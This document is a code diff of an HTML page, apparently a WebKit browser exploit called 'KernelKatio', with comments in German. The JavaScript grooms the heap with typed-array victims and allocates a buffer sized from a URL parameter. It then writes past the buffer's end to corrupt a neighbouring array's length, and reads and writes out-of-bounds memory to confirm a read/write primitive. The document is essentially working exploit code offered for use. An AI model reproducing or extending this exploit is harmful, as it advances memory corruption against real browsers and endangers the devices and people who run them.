@@ -3,20 +3,11 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>KernelKatio WebKit 14.22 Exploit</title>
+    <title>KernelKatio WebKit Exploit - R/W Primitive</title>
     <style>
         body { background-color: #000; color: #0f0; font-family: monospace; padding: 20px; }
         #status { margin-top: 10px; font-size: 1.2em; color: #ff0; }
-        #log { 
-            border: 1px solid #00ff00; 
-            background: #000; 
-            color: #00ff00; 
-            padding: 10px; 
-            min-height: 300px; 
-            white-space: pre-wrap; 
-            font-family: monospace;
-            font-size: 12px;
-        }
+        #log { border: 1px solid #00ff00; padding: 10px; min-height: 300px; white-space: pre-wrap; font-size: 12px; }
         .highlight { color: #f00; font-weight: bold; }
     </style>
 </head>
@@ -41,68 +32,70 @@
         }
 
         function init() {
-            // 1. URL-Parameter auslesen (?size=736)
             const urlParams = new URLSearchParams(window.location.search);
             const sizeParam = urlParams.get('size');
             const TARGET_SIZE = sizeParam ? parseInt(sizeParam) : 728; 
             
             statusEl.textContent = `Status: Testing with Size: ${TARGET_SIZE}`;
-            uiLog(`--- EXPLOIT TRIGGER START (Size: ${TARGET_SIZE}) ---`);
+            uiLog(`--- R/W PRIMITIVE TEST START (Size: ${TARGET_SIZE}) ---`);
 
             try {
-                // 2. Heap Grooming (Der Speicher wird vorbereitet)
-                uiLog("Phase 1: Heap Grooming (Creating victim arrays)...");
+                uiLog("Phase 1: Heap Grooming...");
                 
+                // 1. Victims: Float64Arrays mit Länge 16 (128 Bytes)
                 let victims = [];
-                // Wir erstellen 100 Float64Arrays (jedes ist 16 * 8 = 128 Bytes groß)
-                // Diese dienen als "Opfer" für den Overflow.
-                for (let i = 0; i < 100; i++) {
+                for (let i = 0; i < 1000; i++) {
                     victims.push(new Float64Array(16));
                 }
                 
-                uiLog(`Created ${victims.length} victim arrays.`);
-
-                // 3. Die vulnerable Allokation
-                uiLog(`Phase 2: Allocating ArrayBuffer with size ${TARGET_SIZE}...`);
+                uiLog("Phase 2: Allocating vulnerable buffer...");
                 let vulnBuffer = new ArrayBuffer(TARGET_SIZE);
                 let vulnView = new Uint8Array(vulnBuffer);
                 
-                // Ein zweites Set von Opfern direkt NACH dem Buffer allokieren
+                // 2. Weitere Victims direkt nach dem Buffer
                 let victimsAfter = [];
-                for (let i = 0; i < 100; i++) {
+                for (let i = 0; i < 1000; i++) {
                     victimsAfter.push(new Float64Array(16));
                 }
                 
-                uiLog("Phase 3: Triggering OOB write...");
+                uiLog("Phase 3: Triggering OOB write to corrupt Length...");
                 
-                // 4. Der OOB-Write (Out-of-Bounds)
-                // Wir schreiben über die Grenze hinaus, um das Längenfeld 
-                // des benachbarten Arrays zu überschreiben.
-                // (Wir schreiben ein paar Bytes über das Ende hinaus)
-                for (let i = 0; i < 32; i++) {
-                    vulnView[TARGET_SIZE + i] = 0x41; // 'A'
+                // 3. Der OOB-Write: Wir schreiben 0xFF über die Grenze
+                // Wir zielen auf das Längenfeld des nächsten Arrays
+                for (let i = 0; i < 64; i++) {
+                    vulnView[TARGET_SIZE + i] = 0xFF; 
                 }
 
-                uiLog("OOB write executed. Checking for corruption...");
+                uiLog("Phase 4: Scanning for corrupted length...");
 
-                // 5. Check auf Corruption
-                let corrupted = false;
+                // 4. Check, ob wir ein Array erwischt haben
                 for (let i = 0; i < victimsAfter.length; i++) {
                     let len = victimsAfter[i].length;
-                    // Wenn die Länge nicht mehr 16 ist, haben wir das Längenfeld getroffen!
-                    if (len !== 16) {
+                    
+                    // Wenn die Länge abnormal groß ist, haben wir das Längenfeld getroffen!
+                    if (len > 1000) { 
                         uiLog(`!!! [LENGTH-CORRUPTED] !!!`, true);
-                        uiLog(`Victim array at index ${i} has length: ${len}`, true);
-                        corrupted = true;
-                        statusEl.textContent = `Status: EXPLOIT PRELUDE: [LENGTH-CORRUPTED] achieved! Size: ${TARGET_SIZE}`;
-                        break;
+                        uiLog(`Found corrupted array at index ${i} with length: ${len}`, true);
+                        statusEl.textContent = `Status: EXPLOIT SUCCESS! R/W Primitive acquired. Size: ${TARGET_SIZE}`;
+                        
+                        // Beweis: Wir können jetzt über den Heap hinauslesen/schreiben
+                        try {
+                            // Lese Speicher an Offset 1000 (weit außerhalb des ursprünglichen Arrays)
+                            let leaked = victimsAfter[i][1000];
+                            uiLog(`Leaked 64-bit value from OOB memory: 0x${leaked.toString(16)}`, true);
+                            
+                            // Schreibe einen Testwert in den OOB-Speicher
+                            victimsAfter[i][1000] = 1.2345;
+                            uiLog(`Wrote test value to OOB memory.`, true);
+                        } catch(err) {
+                            uiLog(`Read/Write test failed: ${err}`, true);
+                        }
+                        return;
                     }
                 }
 
-                if (!corrupted) {
-                    uiLog(`No corruption detected at size ${TARGET_SIZE}.`, false);
-                    statusEl.textContent = `Status: Failed at size ${TARGET_SIZE} (No overlap).`;
-                }
+                uiLog(`No corruption detected at size ${TARGET_SIZE}.`, false);
+                statusEl.textContent = `Status: Failed at size ${TARGET_SIZE} (No length corruption).`;
 
             } catch (e) {
                 const errMsg = (e && e.message) ? e.message : String(e);
